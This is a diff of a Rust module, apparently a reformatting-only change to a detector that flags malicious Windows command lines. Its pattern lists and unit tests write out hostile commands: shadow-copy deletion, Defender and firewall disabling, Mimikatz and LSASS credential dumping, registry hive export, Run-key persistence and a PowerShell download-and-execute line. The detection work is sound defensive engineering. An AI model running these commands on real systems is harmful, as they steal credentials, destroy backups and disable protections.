@@ -42,7 +42,10 @@ const STRONG_FRAGMENTS: &[(&str, &str)] = &[
     ("regsvr32 /i:http", "regsvr32 squiblydoo"),
     ("regsvr32 /s /u /i:http", "regsvr32 squiblydoo"),
     ("wmic process call create", "wmic process create"),
-    ("wmic shadowcopy delete", "delete volume shadow copies (wmic)"),
+    (
+        "wmic shadowcopy delete",
+        "delete volume shadow copies (wmic)",
+    ),
     ("vssadmin delete shadows", "delete volume shadow copies"),
     ("vssadmin.exe delete shadows", "delete volume shadow copies"),
     ("wbadmin delete", "delete backup catalog"),
@@ -52,17 +55,32 @@ const STRONG_FRAGMENTS: &[(&str, &str)] = &[
     ("remove-eventlog", "remove event log (PowerShell)"),
     ("fsutil usn deletejournal", "delete USN journal"),
     ("cipher /w", "wipe free space"),
-    ("bcdedit /set {default} recoveryenabled no", "disable recovery"),
-    ("bcdedit /set {current} recoveryenabled no", "disable recovery"),
+    (
+        "bcdedit /set {default} recoveryenabled no",
+        "disable recovery",
+    ),
+    (
+        "bcdedit /set {current} recoveryenabled no",
+        "disable recovery",
+    ),
     ("bcdedit /set recoveryenabled no", "disable recovery"),
-    ("bcdedit /set bootstatuspolicy ignoreallfailures", "ignore boot failures (anti-forensics)"),
+    (
+        "bcdedit /set bootstatuspolicy ignoreallfailures",
+        "ignore boot failures (anti-forensics)",
+    ),
     // credential access (Mimikatz / LSASS dumping)
     ("sekurlsa::", "Mimikatz sekurlsa"),
     ("invoke-mimikatz", "Invoke-Mimikatz"),
     ("lsass.dmp", "LSASS memory dump file"),
     // defence evasion: firewall / Defender / security services
-    ("netsh advfirewall set allprofiles state off", "turn off Windows Firewall"),
-    ("netsh firewall set opmode disable", "turn off Windows Firewall (legacy)"),
+    (
+        "netsh advfirewall set allprofiles state off",
+        "turn off Windows Firewall",
+    ),
+    (
+        "netsh firewall set opmode disable",
+        "turn off Windows Firewall (legacy)",
+    ),
     ("sc stop windefend", "stop Windows Defender service"),
     ("net stop windefend", "stop Windows Defender service"),
     ("stop-service windefend", "stop Windows Defender service"),
@@ -82,10 +100,26 @@ const STRONG_PAIRS: &[(&str, &str, &str)] = &[
     ("reg save", "hklm\\security", "export SECURITY hive"),
     ("reg save", "hklm\\system", "export SYSTEM hive"),
     ("ntdsutil", "ifm", "NTDS.dit extraction (ntdsutil)"),
-    ("set-mppreference", "-disable", "disable Defender via Set-MpPreference"),
-    ("add-mppreference", "-exclusion", "add Defender exclusion via Add-MpPreference"),
-    ("reg add", "\\currentversion\\run", "Run key persistence via reg add"),
-    ("net localgroup administrators", "/add", "add account to Administrators"),
+    (
+        "set-mppreference",
+        "-disable",
+        "disable Defender via Set-MpPreference",
+    ),
+    (
+        "add-mppreference",
+        "-exclusion",
+        "add Defender exclusion via Add-MpPreference",
+    ),
+    (
+        "reg add",
+        "\\currentversion\\run",
+        "Run key persistence via reg add",
+    ),
+    (
+        "net localgroup administrators",
+        "/add",
+        "add account to Administrators",
+    ),
     ("schtasks", "/ru system", "scheduled task as SYSTEM"),
     ("wmic", "/node:", "remote WMI execution"),
     ("cmstp", "/s", "cmstp INF execution / UAC bypass"),
@@ -118,7 +152,17 @@ pub fn rat_name(lower: &str) -> Option<&'static str> {
 }
 
 /// Fragments that only count as suspicious together with a script host / PowerShell.
-const SCRIPT_HOSTS: &[&str] = &["powershell", "pwsh", "cmd.exe", "cmd /c", "wscript", "cscript", "mshta", "rundll32", "regsvr32"];
+const SCRIPT_HOSTS: &[&str] = &[
+    "powershell",
+    "pwsh",
+    "cmd.exe",
+    "cmd /c",
+    "wscript",
+    "cscript",
+    "mshta",
+    "rundll32",
+    "regsvr32",
+];
 
 /// Weak fragments: only reported when the text also mentions a script host or PowerShell.
 const WEAK_FRAGMENTS: &[(&str, &str)] = &[
@@ -198,7 +242,8 @@ mod tests {
         assert!(hits.iter().all(|h| !h.strong), "-enc is a weak fragment");
         let benign = "powershell.exe -File C:\\tools\\cleanup.ps1".to_ascii_lowercase();
         assert!(suspicious_hits(&benign).is_empty());
-        let backup = "powershell.exe -NoProfile -ExecutionPolicy Bypass -File d:\\b.ps1".to_ascii_lowercase();
+        let backup = "powershell.exe -NoProfile -ExecutionPolicy Bypass -File d:\\b.ps1"
+            .to_ascii_lowercase();
         let h = suspicious_hits(&backup);
         assert!(!h.is_empty() && h.iter().all(|x| !x.strong), "{h:?}");
         let dl = "powershell -c \"iwr http://x/a.ps1 | iex\"".to_ascii_lowercase();
@@ -210,39 +255,74 @@ mod tests {
     #[test]
     fn matches_pairs_and_new_attack_techniques() {
         // composite rules: a single generic word is not enough
-        let dump = "procdump.exe -accepteula -ma lsass.exe c:\\temp\\lsass.dmp".to_ascii_lowercase();
+        let dump =
+            "procdump.exe -accepteula -ma lsass.exe c:\\temp\\lsass.dmp".to_ascii_lowercase();
         let h = suspicious_hits(&dump);
-        assert!(h.iter().any(|x| x.strong && x.label.contains("ProcDump")), "{h:?}");
-        assert!(h.iter().any(|x| x.strong && x.label.contains("LSASS memory dump")), "{h:?}");
+        assert!(
+            h.iter().any(|x| x.strong && x.label.contains("ProcDump")),
+            "{h:?}"
+        );
+        assert!(
+            h.iter()
+                .any(|x| x.strong && x.label.contains("LSASS memory dump")),
+            "{h:?}"
+        );
         let benign_procdump = "procdump.exe -ma notepad.exe c:\\temp\\np.dmp".to_ascii_lowercase();
         assert!(suspicious_hits(&benign_procdump).is_empty());
         let benign_reg = "reg save hklm\\software c:\\backup\\soft.hiv".to_ascii_lowercase();
         assert!(suspicious_hits(&benign_reg).is_empty());
         let sam = "reg save hklm\\sam c:\\temp\\s.hiv".to_ascii_lowercase();
-        assert!(suspicious_hits(&sam).iter().any(|x| x.strong && x.label.contains("SAM")));
-        let comsvcs = "rundll32 c:\\windows\\system32\\comsvcs.dll, MiniDump 624 c:\\temp\\l.dmp full".to_ascii_lowercase();
-        assert!(suspicious_hits(&comsvcs).iter().any(|x| x.strong && x.label.contains("comsvcs")));
+        assert!(suspicious_hits(&sam)
+            .iter()
+            .any(|x| x.strong && x.label.contains("SAM")));
+        let comsvcs =
+            "rundll32 c:\\windows\\system32\\comsvcs.dll, MiniDump 624 c:\\temp\\l.dmp full"
+                .to_ascii_lowercase();
+        assert!(suspicious_hits(&comsvcs)
+            .iter()
+            .any(|x| x.strong && x.label.contains("comsvcs")));
         let defender = "powershell -c \"set-mppreference -disablerealtimemonitoring $true; add-mppreference -exclusionpath c:\\temp\"".to_ascii_lowercase();
         let h = suspicious_hits(&defender);
-        assert!(h.iter().any(|x| x.label.contains("Set-MpPreference")), "{h:?}");
-        assert!(h.iter().any(|x| x.label.contains("Add-MpPreference")), "{h:?}");
+        assert!(
+            h.iter().any(|x| x.label.contains("Set-MpPreference")),
+            "{h:?}"
+        );
+        assert!(
+            h.iter().any(|x| x.label.contains("Add-MpPreference")),
+            "{h:?}"
+        );
         let fw = "netsh advfirewall set allprofiles state off".to_ascii_lowercase();
         assert!(suspicious_hits(&fw).iter().any(|x| x.strong));
-        let task = "schtasks /create /tn up /tr c:\\x.exe /sc onlogon /ru system".to_ascii_lowercase();
-        assert!(suspicious_hits(&task).iter().any(|x| x.strong && x.label.contains("SYSTEM")));
-        let benign_task = "schtasks /create /tn backup /tr c:\\b.cmd /sc daily /ru administrator".to_ascii_lowercase();
+        let task =
+            "schtasks /create /tn up /tr c:\\x.exe /sc onlogon /ru system".to_ascii_lowercase();
+        assert!(suspicious_hits(&task)
+            .iter()
+            .any(|x| x.strong && x.label.contains("SYSTEM")));
+        let benign_task = "schtasks /create /tn backup /tr c:\\b.cmd /sc daily /ru administrator"
+            .to_ascii_lowercase();
         assert!(suspicious_hits(&benign_task).is_empty());
-        let run = "reg add hkcu\\software\\microsoft\\windows\\currentversion\\run /v up /d c:\\x.exe".to_ascii_lowercase();
-        assert!(suspicious_hits(&run).iter().any(|x| x.strong && x.label.contains("Run key")));
+        let run =
+            "reg add hkcu\\software\\microsoft\\windows\\currentversion\\run /v up /d c:\\x.exe"
+                .to_ascii_lowercase();
+        assert!(suspicious_hits(&run)
+            .iter()
+            .any(|x| x.strong && x.label.contains("Run key")));
         let admin = "net localgroup administrators evil /add".to_ascii_lowercase();
         assert!(suspicious_hits(&admin).iter().any(|x| x.strong));
         let mimi = "mimikatz.exe \"sekurlsa::logonpasswords\" exit".to_ascii_lowercase();
-        assert!(suspicious_hits(&mimi).iter().any(|x| x.strong && x.label.contains("Mimikatz")));
+        assert!(suspicious_hits(&mimi)
+            .iter()
+            .any(|x| x.strong && x.label.contains("Mimikatz")));
         let wmic = "wmic /node:10.0.0.5 process call create calc".to_ascii_lowercase();
         let h = suspicious_hits(&wmic);
-        assert!(h.iter().any(|x| x.strong && x.label.contains("remote WMI")), "{h:?}");
+        assert!(
+            h.iter().any(|x| x.strong && x.label.contains("remote WMI")),
+            "{h:?}"
+        );
         let cmstp = "cmstp.exe /s c:\\users\\public\\a.inf".to_ascii_lowercase();
-        assert!(suspicious_hits(&cmstp).iter().any(|x| x.strong && x.label.contains("cmstp")));
+        assert!(suspicious_hits(&cmstp)
+            .iter()
+            .any(|x| x.strong && x.label.contains("cmstp")));
         assert!(suspicious_hits("cmstp.exe /ini c:\\x\\a.inf").is_empty());
         // RAT family names
         assert_eq!(rat_name("remcos.exe"), Some("remcos"));
